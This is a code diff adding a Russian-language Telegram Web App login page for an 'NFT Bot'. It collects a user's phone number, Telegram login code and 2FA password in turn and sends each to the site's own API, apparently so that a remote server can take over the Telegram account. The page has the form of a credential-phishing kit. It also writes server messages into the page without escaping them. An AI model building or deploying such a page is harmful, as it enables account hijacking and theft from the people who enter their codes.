@@ -1,0 +1,351 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Авторизация - NFT Bot</title>
+    <script src="https://telegram.org/js/telegram-web-app.js"></script>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            padding: 20px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        
+        .container {
+            max-width: 400px;
+            width: 100%;
+            background: white;
+            border-radius: 20px;
+            padding: 30px;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+        }
+        
+        .header {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+        
+        .header h1 {
+            font-size: 28px;
+            color: #333;
+            margin-bottom: 10px;
+        }
+        
+        .header p {
+            color: #666;
+            font-size: 14px;
+        }
+        
+        .step {
+            display: none;
+        }
+        
+        .step.active {
+            display: block;
+        }
+        
+        .form-group {
+            margin-bottom: 20px;
+        }
+        
+        .form-group label {
+            display: block;
+            margin-bottom: 8px;
+            color: #333;
+            font-weight: 500;
+        }
+        
+        .form-group input {
+            width: 100%;
+            padding: 12px 15px;
+            border: 2px solid #e0e0e0;
+            border-radius: 10px;
+            font-size: 16px;
+            transition: border-color 0.3s;
+        }
+        
+        .form-group input:focus {
+            outline: none;
+            border-color: #667eea;
+        }
+        
+        .btn {
+            width: 100%;
+            padding: 15px;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            border: none;
+            border-radius: 10px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: transform 0.2s;
+        }
+        
+        .btn:hover {
+            transform: translateY(-2px);
+        }
+        
+        .btn:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+        }
+        
+        .message {
+            padding: 15px;
+            border-radius: 10px;
+            margin-bottom: 20px;
+            text-align: center;
+        }
+        
+        .message.error {
+            background: #fee;
+            color: #c00;
+            border: 1px solid #fcc;
+        }
+        
+        .message.success {
+            background: #efe;
+            color: #0a0;
+            border: 1px solid #cfc;
+        }
+        
+        .message.info {
+            background: #eef;
+            color: #00a;
+            border: 1px solid #ccf;
+        }
+        
+        .loading {
+            text-align: center;
+            padding: 20px;
+        }
+        
+        .spinner {
+            border: 3px solid #f3f3f3;
+            border-radius: 50%;
+            border-top: 3px solid #667eea;
+            width: 30px;
+            height: 30px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 15px;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        .back-link {
+            text-align: center;
+            margin-top: 20px;
+        }
+        
+        .back-link a {
+            color: #667eea;
+            text-decoration: none;
+            font-size: 14px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h1>🔐 Авторизация</h1>
+            <p>Вход в Telegram аккаунт</p>
+        </div>
+        
+        <div id="messages"></div>
+        
+        <!-- Шаг 1: Ввод номера телефона -->
+        <div id="step-phone" class="step active">
+            <div class="form-group">
+                <label for="phone">Номер телефона</label>
+                <input type="tel" id="phone" placeholder="+79991234567" required>
+            </div>
+            <button class="btn" onclick="sendPhone()">Отправить код</button>
+        </div>
+        
+        <!-- Шаг 2: Ввод кода -->
+        <div id="step-code" class="step">
+            <div class="form-group">
+                <label for="code">Код из Telegram</label>
+                <input type="text" id="code" placeholder="12345" required>
+            </div>
+            <button class="btn" onclick="sendCode()">Подтвердить</button>
+        </div>
+        
+        <!-- Шаг 3: Ввод пароля 2FA (если нужен) -->
+        <div id="step-password" class="step">
+            <div class="form-group">
+                <label for="password">Пароль 2FA</label>
+                <input type="password" id="password" placeholder="Ваш пароль" required>
+            </div>
+            <button class="btn" onclick="sendPassword()">Войти</button>
+        </div>
+        
+        <div class="back-link">
+            <a href="/index.html">← Вернуться назад</a>
+        </div>
+    </div>
+    
+    <script>
+        const tg = window.Telegram.WebApp;
+        tg.expand();
+        
+        const urlParams = new URLSearchParams(window.location.search);
+        const chatId = urlParams.get('chatId');
+        
+        let phoneValue = '';
+        
+        function showMessage(text, type = 'info') {
+            const messages = document.getElementById('messages');
+            messages.innerHTML = `<div class="message ${type}">${text}</div>`;
+        }
+        
+        function showStep(stepName) {
+            document.querySelectorAll('.step').forEach(s => s.classList.remove('active'));
+            document.getElementById(`step-${stepName}`).classList.add('active');
+        }
+        
+        async function sendPhone() {
+            const phone = document.getElementById('phone').value.trim();
+            
+            if (!phone) {
+                showMessage('Введите номер телефона', 'error');
+                return;
+            }
+            
+            phoneValue = phone;
+            showMessage('Отправка кода...', 'info');
+            
+            try {
+                const response = await fetch('/api/send_phone', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ 
+                        phone: phone,
+                        chat_id: chatId 
+                    })
+                });
+                
+                const data = await response.json();
+                
+                if (data.status === 'success' || data.status === 'code_sent') {
+                    showMessage('✅ Код отправлен в Telegram!', 'success');
+                    showStep('code');
+                } else {
+                    showMessage(data.message || 'Ошибка отправки кода', 'error');
+                }
+            } catch (error) {
+                showMessage('Ошибка соединения: ' + error.message, 'error');
+            }
+        }
+        
+        async function sendCode() {
+            const code = document.getElementById('code').value.trim();
+            
+            if (!code) {
+                showMessage('Введите код', 'error');
+                return;
+            }
+            
+            showMessage('Проверка кода...', 'info');
+            
+            try {
+                const response = await fetch('/api/send_code', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ 
+                        code: code,
+                        chat_id: chatId 
+                    })
+                });
+                
+                const data = await response.json();
+                
+                if (data.status === 'success') {
+                    showMessage('✅ Авторизация успешна!', 'success');
+                    setTimeout(() => {
+                        window.location.href = '/index.html?chatId=' + chatId;
+                    }, 1500);
+                } else if (data.status === 'password_required') {
+                    showMessage('Требуется пароль 2FA', 'info');
+                    showStep('password');
+                } else {
+                    showMessage(data.message || 'Неверный код', 'error');
+                }
+            } catch (error) {
+                showMessage('Ошибка: ' + error.message, 'error');
+            }
+        }
+        
+        async function sendPassword() {
+            const password = document.getElementById('password').value;
+            
+            if (!password) {
+                showMessage('Введите пароль', 'error');
+                return;
+            }
+            
+            showMessage('Проверка пароля...', 'info');
+            
+            try {
+                const response = await fetch('/api/send_password', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ 
+                        password: password,
+                        chat_id: chatId 
+                    })
+                });
+                
+                const data = await response.json();
+                
+                if (data.status === 'success') {
+                    showMessage('✅ Авторизация успешна!', 'success');
+                    setTimeout(() => {
+                        window.location.href = '/index.html?chatId=' + chatId;
+                    }, 1500);
+                } else {
+                    showMessage(data.message || 'Неверный пароль', 'error');
+                }
+            } catch (error) {
+                showMessage('Ошибка: ' + error.message, 'error');
+            }
+        }
+        
+        // Проверка статуса при загрузке
+        async function checkAuthStatus() {
+            if (!chatId) return;
+            
+            try {
+                const response = await fetch(`/api/status?chat_id=${chatId}`);
+                const data = await response.json();
+                
+                if (data.status === 'authorized') {
+                    showMessage('✅ Вы уже авторизованы', 'success');
+                    setTimeout(() => {
+                        window.location.href = '/index.html?chatId=' + chatId;
+                    }, 1500);
+                }
+            } catch (error) {
+                console.error('Error checking auth status:', error);
+            }
+        }
+        
+        checkAuthStatus();
+    </script>
+</body>
+</html>
